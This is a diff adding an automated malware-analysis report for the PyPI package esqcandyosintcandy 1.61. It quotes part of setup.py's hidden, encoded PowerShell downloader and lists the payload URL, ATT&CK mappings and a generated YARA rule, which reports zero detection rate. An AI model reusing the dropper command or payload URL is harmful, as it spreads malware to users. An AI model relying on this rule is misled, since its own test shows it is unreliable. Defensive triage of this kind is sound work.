@@ -1,0 +1,166 @@
+{
+  "package": {
+    "name": "esqcandyosintcandy",
+    "version": "1.61",
+    "sha256": "b41b777bc8345686be264f75121f951c70a2f93348ae990d7d7b1c2051f8fa7d",
+    "files_count": 11
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải mã PowerShell encoded và chạy ẩn.",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "setup.py",
+        "line": 9,
+        "snippet": "subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoALwAvA…"
+      },
+      "evidence_ids": [
+        "E3",
+        "E4"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://github.com/T4hg/eee/raw/master/Stage1.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "~/WindowsCache.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI esqcandyosintcandy==1.61 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "guarddog_scan: rule threat-process-download-exec tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "static_facts: rule T1027 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:9",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"b41b777bc8345686be264f75121f951c70a2f93348ae990d7d7b1c2051f8fa7d\"\n        package = \"esqcandyosintcandy==1.61\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $code0 = \"cQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoA\" ascii\n        $near0 = \"subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand\" ascii\n        $near1 = \"except: pass\" ascii\n        $near2 = \"if not os.path.exists('tahg'):\" ascii\n        $near3 = \"name = 'esqcandyosintcandy',\" ascii\n        $near4 = \"packages = ['modlib'],\" ascii\n        $near5 = \"version = '1.22',\" ascii\n        $near6 = \"description = 'A library for creating a terminal user interface'\" ascii\n    condition:\n        filesize < 2MB and (any of ($code*) or 5 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 1,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7695,
+    "seconds": 15.14,
+    "ram_peak_mb": 459.3,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 5,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule GuardDog threat-process-powershell-encoded",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "check": {
+      "data": "",
+      "destination": "www.esquelesquad.rip",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "semgrep_scan",
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 15,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ms": 552
+    },
+    "package_subdir": "2023-03-03-esqcandyosintcandy-v1.61/esqcandyosintcandy-1.61"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_020742_125315_2023-03-03-esqcandyosintcandy-v1.61.jsonl"
+}
